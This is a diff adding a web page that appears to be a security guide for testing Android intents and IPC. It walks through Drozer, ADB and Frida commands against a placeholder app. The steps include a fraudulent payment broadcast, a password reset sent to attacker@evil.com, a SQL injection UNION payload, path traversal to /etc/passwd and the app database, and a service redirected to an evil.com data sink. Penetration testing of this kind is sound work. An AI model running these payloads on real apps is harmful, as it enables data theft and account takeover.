@@ -1,0 +1,208 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Testing Android Intents for Vulnerabilities | risks.dev</title>
+<meta name="description" content="Tests Android inter-process communication (IPC) through intents for vulnerabilities including intent injection, unauthorized component access,...">
+<link rel="canonical" href="https://risks.dev/wiki/guides/testing-android-intents-for-vulnerabilities">
+<meta property="og:title" content="Testing Android Intents for Vulnerabilities | risks.dev">
+<meta property="og:description" content="Tests Android inter-process communication (IPC) through intents for vulnerabilities including intent injection, unauthorized component access,...">
+<meta property="og:url" content="https://risks.dev/wiki/guides/testing-android-intents-for-vulnerabilities">
+<meta property="og:type" content="website">
+<meta name="agent:instructions" content="Use this search API to find security guides on this site with keywords, instead of crawling individual pages. Results are returned in Markdown.">
+<meta name="agent:endpoint" content="https://risks.dev/.well-known/search?q={query}">
+<meta name="agent:method" content="GET">
+<meta name="agent:documentation" content="https://developers.cloudflare.com/ai-search/how-to/search-for-agents/">
+<link rel="icon" href="/favicon.svg" type="image/svg+xml">
+<link rel="stylesheet" href="/site.css">
+<script src="/webmcp.js" defer></script>
+</head>
+<body>
+<a class="skip" href="#main">Skip to content</a>
+<header class="top wrap">
+  <a class="brand" href="/"><img src="/favicon.svg" alt="" width="28" height="28">risks.dev</a>
+  <nav aria-label="Main"><a href="/#connect">Connect</a><a href="/wiki">Wiki</a><a href="/support">Support</a></nav>
+</header>
+<main id="main">
+<article class="wrap prose wiki">
+<nav class="crumbs" aria-label="Breadcrumb"><a href="/wiki">Wiki</a> <span aria-hidden="true">/</span> <a href="/wiki/guides">Guides</a> <span aria-hidden="true">/</span> <a href="/wiki/subjects/mobile-security">Mobile security</a></nav>
+<h1>Testing Android Intents for Vulnerabilities</h1>
+<p class="lead">Tests Android inter-process communication (IPC) through intents for vulnerabilities including intent injection, unauthorized component access, broadcast sniffing, pending intent hijacking, and content provider data leakage. Use when assessing Android app attack surface through exported components, testing intent-based data flows, or evaluating IPC security. Activates for requests involving Android intent security, IPC testing, exported component analysis, or Drozer assessment.</p>
+<p class="notice"><strong>Authorized testing only.</strong> This guide covers attack or security testing techniques. Use it only on systems you own or have written permission to test.</p>
+<details class="toc"><summary>On this page</summary><ul><li><a href="#s-when-to-use">When to Use</a></li><li><a href="#s-prerequisites">Prerequisites</a></li><li><a href="#s-workflow">Workflow</a></li><li><a href="#s-key-concepts">Key Concepts</a></li><li><a href="#s-tools-systems">Tools &amp; Systems</a></li><li><a href="#s-common-pitfalls">Common Pitfalls</a></li></ul></details>
+<h2 id="s-when-to-use">When to Use</h2>
+<p>Use this skill when:</p>
+<ul>
+<li>Assessing Android app exported activities, services, receivers, and content providers</li>
+<li>Testing for intent injection and unauthorized component invocation</li>
+<li>Evaluating broadcast receiver security for sensitive data exposure</li>
+<li>Performing IPC-focused penetration testing on Android applications</li>
+</ul>
+<p><strong>Do not use</strong> on production devices without explicit authorization.</p>
+<h2 id="s-prerequisites">Prerequisites</h2>
+<ul>
+<li>Rooted Android device or emulator with ADB</li>
+<li>Drozer agent installed on target device (<code>drozer agent.apk</code>)</li>
+<li>Drozer console on host (<code>pip install drozer</code>)</li>
+<li>Target APK decompiled with apktool for AndroidManifest.xml analysis</li>
+<li>Frida for runtime intent monitoring</li>
+</ul>
+<h2 id="s-workflow">Workflow</h2>
+<h3 id="s-step-1-enumerate-exported-components">Step 1: Enumerate Exported Components</h3>
+<pre tabindex="0"><code># Using Drozer
+drozer console connect
+run app.package.info -a com.target.app
+run app.package.attacksurface com.target.app
+
+# Output shows:
+# X activities exported
+# X broadcast receivers exported
+# X content providers exported
+# X services exported
+
+# List exported activities
+run app.activity.info -a com.target.app
+
+# List exported services
+run app.service.info -a com.target.app
+
+# List exported receivers
+run app.broadcast.info -a com.target.app
+
+# List content providers
+run app.provider.info -a com.target.app</code></pre>
+<h3 id="s-step-2-test-exported-activities">Step 2: Test Exported Activities</h3>
+<pre tabindex="0"><code># Launch exported activities directly
+run app.activity.start --component com.target.app com.target.app.AdminActivity
+
+# Launch with intent extras
+run app.activity.start --component com.target.app com.target.app.ProfileActivity \
+  --extra string user_id 1337
+
+# Test intent injection via data URI
+adb shell am start -a android.intent.action.VIEW \
+  -d &quot;content://com.target.app/users/admin&quot; com.target.app
+
+# If admin activity opens without auth, report as authorization bypass</code></pre>
+<h3 id="s-step-3-test-broadcast-receivers">Step 3: Test Broadcast Receivers</h3>
+<pre tabindex="0"><code># Send broadcast to exported receivers
+run app.broadcast.send --action com.target.app.PROCESS_PAYMENT \
+  --extra string amount &quot;0.01&quot; --extra string recipient &quot;attacker&quot;
+
+# Sniff broadcasts for sensitive data
+run app.broadcast.sniff --action com.target.app.USER_LOGIN
+
+# Via ADB
+adb shell am broadcast -a com.target.app.RESET_PASSWORD \
+  --es email &quot;attacker@evil.com&quot;</code></pre>
+<h3 id="s-step-4-test-content-providers">Step 4: Test Content Providers</h3>
+<pre tabindex="0"><code># Query content providers for data leakage
+run app.provider.query content://com.target.app.provider/users
+run app.provider.query content://com.target.app.provider/users --projection &quot;password&quot;
+
+# Test SQL injection in content providers
+run app.provider.query content://com.target.app.provider/users \
+  --selection &quot;1=1) UNION SELECT username,password FROM users--&quot;
+
+# Test path traversal
+run app.provider.read content://com.target.app.provider/../../etc/passwd
+run app.provider.download content://com.target.app.provider/../databases/app.db /tmp/stolen.db
+
+# Find injectable providers
+run scanner.provider.injection -a com.target.app
+run scanner.provider.traversal -a com.target.app</code></pre>
+<h3 id="s-step-5-test-pending-intent-vulnerabilities">Step 5: Test Pending Intent Vulnerabilities</h3>
+<pre tabindex="0"><code>// Monitor PendingIntent creation via Frida
+Java.perform(function() {
+    var PendingIntent = Java.use(&quot;android.app.PendingIntent&quot;);
+
+    PendingIntent.getActivity.overload(&quot;android.content.Context&quot;, &quot;int&quot;,
+        &quot;android.content.Intent&quot;, &quot;int&quot;).implementation =
+        function(context, requestCode, intent, flags) {
+            console.log(&quot;[PendingIntent] getActivity:&quot;);
+            console.log(&quot;  Intent: &quot; + intent.toString());
+            console.log(&quot;  Flags: &quot; + flags);
+
+            // Check for FLAG_IMMUTABLE (secure) vs FLAG_MUTABLE (vulnerable)
+            var FLAG_MUTABLE = 0x02000000;
+            if ((flags &amp; FLAG_MUTABLE) !== 0) {
+                console.log(&quot;  [VULN] FLAG_MUTABLE - PendingIntent can be modified by receiver&quot;);
+            }
+            return this.getActivity(context, requestCode, intent, flags);
+        };
+});</code></pre>
+<h3 id="s-step-6-test-service-binding">Step 6: Test Service Binding</h3>
+<pre tabindex="0"><code># Attempt to bind to exported services
+run app.service.start --action com.target.app.SYNC_SERVICE \
+  --extra string server &quot;https://evil.com/data_sink&quot;
+
+run app.service.send com.target.app com.target.app.MessengerService \
+  --msg 1 0 0 --extra string command &quot;dump_database&quot; --bundle-as-obj</code></pre>
+<h2 id="s-key-concepts">Key Concepts</h2>
+<div class="table" tabindex="0"><table>
+<thead>
+<tr>
+<th>Term</th>
+<th>Definition</th>
+</tr>
+</thead>
+<tbody><tr>
+<td><strong>Exported Component</strong></td>
+<td>Android component (activity/service/receiver/provider) accessible to other apps on the device</td>
+</tr>
+<tr>
+<td><strong>Intent</strong></td>
+<td>Messaging object for requesting actions from other components; can be explicit (target specified) or implicit (action-based)</td>
+</tr>
+<tr>
+<td><strong>Pending Intent</strong></td>
+<td>Token wrapping an intent for future execution by another app; mutable PendingIntents can be modified by recipients</td>
+</tr>
+<tr>
+<td><strong>Content Provider</strong></td>
+<td>Component for structured data sharing between apps; SQL injection target if query parameters are not sanitized</td>
+</tr>
+<tr>
+<td><strong>Broadcast Receiver</strong></td>
+<td>Component receiving system or app broadcasts; exported receivers can be triggered by any app</td>
+</tr>
+</tbody></table></div>
+<h2 id="s-tools-systems">Tools &amp; Systems</h2>
+<ul>
+<li><strong>Drozer</strong>: Android security assessment framework for IPC testing with pre-built modules</li>
+<li><strong>ADB</strong>: Command-line tool for invoking intents, starting activities, and sending broadcasts</li>
+<li><strong>Frida</strong>: Runtime monitoring of intent handling and PendingIntent creation</li>
+<li><strong>apktool</strong>: APK decompilation for AndroidManifest.xml analysis of component export status</li>
+<li><strong>Intent Fuzzer</strong>: Automated tool for fuzzing intent parameters across exported components</li>
+</ul>
+<h2 id="s-common-pitfalls">Common Pitfalls</h2>
+<ul>
+<li><strong>android:exported default changed in API 31</strong>: Components with intent filters default to exported=true below API 31 but exported=false at API 31+. Check targetSdkVersion.</li>
+<li><strong>Permission-protected components</strong>: An exported component may still require a permission. Test with and without the required permission.</li>
+<li><strong>Implicit intents vs explicit</strong>: Only implicit intents (action-based) are interceptable by other apps. Explicit intents (specifying target) are secure.</li>
+<li><strong>Custom permissions</strong>: Apps can define custom permissions with different protection levels (normal, dangerous, signature). Signature-level permissions are only grantable to apps signed with the same certificate.</li>
+</ul>
+
+<h2 id="about-this-guide">About this guide</h2>
+<ul>
+<li>Subject: <a href="/wiki/subjects/mobile-security">Mobile security</a></li>
+<li>Name to use with <a href="/wiki/mcp-tools#get_skill">get_skill</a>: <code>testing-android-intents-for-vulnerabilities</code></li>
+<li>MITRE ATT&amp;CK: T1059, T1056, T1036, T1078, T1055</li>
+<li>NIST CSF: PR.PS-01, PR.AA-05, ID.RA-01, DE.CM-09</li>
+<li>Tools: <a href="/wiki/security-tools#t-drozer">Drozer</a>, <a href="/wiki/security-tools#t-adb">ADB</a>, <a href="/wiki/security-tools#t-frida">Frida</a>, <a href="/wiki/security-tools#t-apktool">apktool</a>, <a href="/wiki/security-tools#t-intent-fuzzer">Intent Fuzzer</a></li>
+<li><a href="/skills/testing-android-intents-for-vulnerabilities/SKILL.md">Markdown file</a></li>
+</ul>
+<p>From <a href="https://github.com/mukul975/Anthropic-Cybersecurity-Skills">Anthropic-Cybersecurity-Skills</a> by mukul975, <a href="/LICENSE.txt">Apache 2.0</a>. It can be wrong or out of date, so review commands before running them.</p>
+<h2 id="related-guides">Related guides</h2>
+<ul><li><a href="/wiki/guides/detecting-mobile-malware-behavior">Detecting Mobile Malware Behavior</a></li><li><a href="/wiki/guides/exploiting-deeplink-vulnerabilities">Exploiting Deep Link Vulnerabilities</a> <span class="badge">Authorized testing</span></li><li><a href="/wiki/guides/exploiting-insecure-data-storage-in-mobile">Exploiting Insecure Data Storage in Mobile</a> <span class="badge">Authorized testing</span></li><li><a href="/wiki/guides/performing-android-app-static-analysis-with-mobsf">Performing Android App Static Analysis with MobSF</a></li><li><a href="/wiki/guides/performing-dynamic-analysis-of-android-app">Performing Dynamic Analysis of Android App</a> <span class="badge">Authorized testing</span></li></ul>
+</article>
+</main>
+<footer>
+  <div class="wrap">
+    <p>Skill guides: <a href="https://github.com/mukul975/Anthropic-Cybersecurity-Skills">Anthropic-Cybersecurity-Skills</a> by mukul975, used under the <a href="/LICENSE.txt">Apache 2.0 license</a>. risks.dev is an independent project and isn't affiliated with Anthropic.</p>
+    <nav aria-label="Footer"><a href="/support">Support</a><a href="/privacy">Privacy</a><a href="/llms.txt">llms.txt</a></nav>
+  </div>
+</footer>
+</body>
+</html>
